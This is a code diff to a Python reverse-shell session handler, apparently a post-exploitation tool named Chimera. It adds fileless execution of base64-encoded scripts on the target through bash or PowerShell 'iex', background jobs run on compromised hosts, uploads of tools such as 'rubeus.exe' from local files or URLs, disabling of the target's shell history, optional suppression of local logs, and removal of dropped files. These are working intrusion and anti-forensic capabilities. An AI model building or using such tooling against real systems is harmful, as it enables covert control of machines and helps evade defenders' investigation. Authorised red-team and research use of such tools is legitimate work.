@@ -6,9 +6,9 @@ from __future__ import annotations
 import os
 import re
 import select
+import shlex
 import signal
 import socket
-import struct
 import sys
 import termios
 import threading
@@ -75,15 +75,22 @@ class Session:
         self.pty = False            # upgraded to a real PTY?
         self.alive = True
         self.attached = False
+        self.cwd = ""               # remote working dir (used for transfers)
+        self.uploaded: list[str] = []   # remote paths we dropped, for cleanup
 
         self._capture: _Capture | None = None
         self._cap_lock = threading.Lock()
         self._scrollback = bytearray()
         self._send_lock = threading.Lock()
 
-        logname = f"{self.created:%Y%m%d-%H%M%S}_{peer[0]}_{peer[1]}.log"
-        self.logpath = config.LOG_DIR / logname
-        self._log = open(self.logpath, "ab", buffering=0)
+        opts = getattr(manager, "options", None)
+        if getattr(opts, "no_log", False):
+            self.logpath = None
+            self._log = None
+        else:
+            logname = f"{self.created:%Y%m%d-%H%M%S}_{peer[0]}_{peer[1]}.log"
+            self.logpath = config.LOG_DIR / logname
+            self._log = open(self.logpath, "ab", buffering=0)
 
         self._reader = threading.Thread(target=self._read_loop, daemon=True)
         self._reader.start()
@@ -134,10 +141,11 @@ class Session:
                 break
             if not data:
                 break
-            try:
-                self._log.write(data)
-            except OSError:
-                pass
+            if self._log is not None:
+                try:
+                    self._log.write(data)
+                except OSError:
+                    pass
             self._scrollback += data
             if len(self._scrollback) > config.SCROLLBACK:
                 del self._scrollback[: -config.SCROLLBACK]
@@ -182,6 +190,131 @@ class Session:
         if not ok:
             ui.warn(f"[{self.label}] command timed out after {timeout}s")
         return cap.result()
+
+    # ------------------------------------------------------------------ #
+    # remote working directory                                           #
+    # ------------------------------------------------------------------ #
+    def refresh_cwd(self) -> str:
+        """Ask the target where it is and cache it for transfers."""
+        if self.os_type == "windows":
+            out = self.exec_cmd("cd", timeout=8)
+        else:
+            out = self.exec_cmd("pwd", timeout=8)
+        lines = [l.strip() for l in out.decode(errors="replace").splitlines()
+                 if l.strip()]
+        if lines:
+            self.cwd = lines[-1]
+        return self.cwd
+
+    def cd(self, path: str) -> str:
+        """Change the remote directory (persists: same shell)."""
+        if self.os_type == "windows":
+            self.exec_cmd(f'cd /d "{path}"', timeout=8)
+        else:
+            self.exec_cmd(f"cd {shlex.quote(path)}", timeout=8)
+        return self.refresh_cwd()
+
+    def _is_abs(self, p: str) -> bool:
+        if self.os_type == "windows":
+            return bool(re.match(r"^[A-Za-z]:[\\/]", p)) or p.startswith("\\")
+        return p.startswith("/") or p.startswith("~")
+
+    def resolve_remote(self, path: str) -> str:
+        """Turn a user-supplied remote path into an absolute one.
+
+        A bare name like 'rubeus.exe' resolves against the shell's current
+        directory, exactly like evil-winrm's upload. Absolute paths pass
+        through untouched.
+        """
+        if self._is_abs(path):
+            return path
+        base = self.cwd or self.refresh_cwd()
+        if not base:
+            base = (config.REMOTE_WORKDIR_WIN if self.os_type == "windows"
+                    else config.REMOTE_WORKDIR_UNIX)
+        sep = "\\" if self.os_type == "windows" else "/"
+        return f"{base.rstrip(chr(92) + chr(47))}{sep}{path}"
+
+    # ------------------------------------------------------------------ #
+    # background module runner                                           #
+    # ------------------------------------------------------------------ #
+    def run_background(self, run_cmd: str, label: str,
+                       fetch: bool = True, timeout: float = 1800.0) -> Path:
+        """Launch a command on the target in the background, redirected to a
+        remote file, and (optionally) pull that file down when it finishes.
+
+        This keeps the shell channel free: the tool runs detached on the
+        target, and a watcher thread downloads its output once a .done
+        sentinel appears. Returns the local log path it will write to.
+        """
+        wd = self.remote_workdir()
+        sep = "\\" if self.os_type == "windows" else "/"
+        tag = _rand_tag()[:8]
+        out_remote = f"{wd}{sep}{label}_{tag}.out"
+        done_remote = out_remote + ".done"
+        mod_dir = config.LOG_DIR / "modules"
+        mod_dir.mkdir(parents=True, exist_ok=True)
+        local_log = mod_dir / f"{label}_{tag}.log"
+
+        if self.os_type == "windows":
+            launch = (f'start /b cmd /c "( {run_cmd} ) > {out_remote} 2>&1 '
+                      f'& echo done > {done_remote}"')
+        else:
+            # Redirect the whole job (a group), then drop a .done sentinel.
+            # The trailing '&' lives inside a subshell so exec_cmd's own
+            # '{ ...; }' wrapper does not form the invalid sequence '& ; }'.
+            inner = (f"{{ {run_cmd} ; }} > {out_remote} 2>&1; "
+                     f"echo done > {done_remote}")
+            launch = f"( nohup sh -c {shlex.quote(inner)} >/dev/null 2>&1 & )"
+        self.exec_cmd(launch, timeout=20)
+        self.uploaded.extend([out_remote, done_remote])
+        if not self.manager.quiet:
+            ui.good(f"[{label}] running in background on target "
+                    f"-> {out_remote}")
+
+        if fetch:
+            threading.Thread(
+                target=self._watch_and_fetch,
+                args=(out_remote, done_remote, local_log, label, timeout),
+                daemon=True).start()
+        return local_log
+
+    def _watch_and_fetch(self, out_remote, done_remote, local_log,
+                         label, timeout) -> None:
+        deadline = time.time() + timeout
+        poll = f"[ -f {done_remote} ] && echo YES || echo NO" \
+            if self.os_type != "windows" else \
+            f'if exist "{done_remote}" (echo YES) else (echo NO)'
+        while time.time() < deadline and self.alive:
+            time.sleep(6)
+            if self._capture is not None or self.attached:
+                continue  # stay out of the way of live interaction
+            res = self.exec_cmd(poll, timeout=8).decode(errors="replace")
+            if "YES" in res:
+                break
+        if not self.alive:
+            return
+        data = self.download(out_remote, config.LOG_DIR / "modules")
+        if data and not self.manager.quiet:
+            ui.good(f"[{label}] finished -> {data}")
+
+    # ------------------------------------------------------------------ #
+    # run a script in memory (no file on disk)                           #
+    # ------------------------------------------------------------------ #
+    def exec_script(self, data: bytes, interpreter: str = "bash",
+                    timeout: float = 120.0) -> bytes:
+        """Pipe a script into an interpreter on the target without touching
+        the target's disk (base64 -> decode -> interpreter stdin)."""
+        import base64 as _b64
+        b64 = _b64.b64encode(data).decode()
+        if self.os_type == "windows":
+            # powershell: decode base64 and invoke.
+            cmd = (f"powershell -nop -c \"$s=[Text.Encoding]::UTF8."
+                   f"GetString([Convert]::FromBase64String('{b64}'));"
+                   f"iex $s\"")
+        else:
+            cmd = f"echo {b64} | base64 -d | {interpreter}"
+        return self.exec_cmd(cmd, timeout=timeout)
 
     # ------------------------------------------------------------------ #
     # PTY upgrade                                                         #
@@ -235,9 +368,12 @@ class Session:
 
         self.send(payload + "\n")
         time.sleep(0.4)
+        opts = getattr(self.manager, "options", None)
+        hist = "" if getattr(opts, "keep_history", False) else \
+            "export HISTFILE=/dev/null; unset HISTFILE 2>/dev/null; "
         # Harden the remote terminal and advertise our window size.
         self.send(
-            "export TERM=xterm-256color; export SHELL=/bin/bash; "
+            f"{hist}export TERM=xterm-256color; export SHELL=/bin/bash; "
             f"stty rows {rows} cols {cols} 2>/dev/null\n")
         time.sleep(0.2)
         self.pty = True
@@ -378,22 +514,71 @@ class Session:
         got = re.search(rb"\d+", chk)
         size = int(got.group()) if got else -1
         if size == len(data):
+            if remote_path not in self.uploaded:
+                self.uploaded.append(remote_path)
             ui.good(f"uploaded {len(data)} bytes -> {remote_path}")
             return True
         ui.warn(f"upload size mismatch (sent {len(data)}, remote {size}) "
                 f"-> {remote_path}")
         return size > 0
 
-    def upload(self, local_path: Path, remote_path: str | None = None) -> bool:
-        local_path = Path(local_path)
-        if not local_path.is_file():
-            ui.err(f"no such file: {local_path}")
-            return False
+    def upload(self, local: str, remote_path: str | None = None) -> bool:
+        """Push a local file (or an http(s)/ftp URL) to the target.
+
+        With no remote path the file lands in the shell's *current*
+        directory under its own name, like evil-winrm. A relative remote
+        path is taken relative to that directory; an absolute one is used
+        as given; one ending in a separator is treated as a directory.
+        """
+        local = str(local)
+        if re.match(r"^(https?|ftp)://", local, re.I):
+            data, name = self._fetch_url(local)
+            if data is None:
+                return False
+        else:
+            lp = Path(local).expanduser()
+            if not lp.is_file():
+                ui.err(f"no such file: {lp}")
+                return False
+            data, name = lp.read_bytes(), lp.name
+
         if remote_path is None:
-            wd = self.remote_workdir()
-            sep = "\\" if self.os_type == "windows" else "/"
-            remote_path = f"{wd}{sep}{local_path.name}"
-        return self.upload_bytes(local_path.read_bytes(), remote_path)
+            remote_path = name
+        elif remote_path.endswith(("/", "\\")):
+            remote_path = remote_path + name
+        remote_path = self.resolve_remote(remote_path)
+        return self.upload_bytes(data, remote_path)
+
+    @staticmethod
+    def _fetch_url(url: str):
+        import urllib.request
+        try:
+            ui.info(f"fetching {url}")
+            req = urllib.request.Request(url, headers={"User-Agent": "chimera"})
+            with urllib.request.urlopen(req, timeout=60) as r:  # noqa: S310
+                data = r.read()
+            name = url.rstrip("/").split("/")[-1] or "download.bin"
+            return data, name
+        except Exception as exc:  # noqa: BLE001
+            ui.err(f"fetch failed: {exc}")
+            return None, None
+
+    def cleanup(self) -> int:
+        """Remove every file/dir Chimera uploaded or wrote on the target."""
+        targets = list(dict.fromkeys(self.uploaded))
+        targets.append(config.REMOTE_WORKDIR_WIN if self.os_type == "windows"
+                       else config.REMOTE_WORKDIR_UNIX)
+        n = 0
+        for t in targets:
+            if self.os_type == "windows":
+                self.exec_cmd(f'del /f /q "{t}" 2>nul & rmdir /s /q "{t}" 2>nul',
+                              timeout=10)
+            else:
+                self.exec_cmd(f"rm -rf {shlex.quote(t)} 2>/dev/null", timeout=10)
+            n += 1
+        self.uploaded.clear()
+        ui.good(f"[{self.label}] cleaned up {n} path(s)")
+        return n
 
     # ------------------------------------------------------------------ #
     def kill(self) -> None:
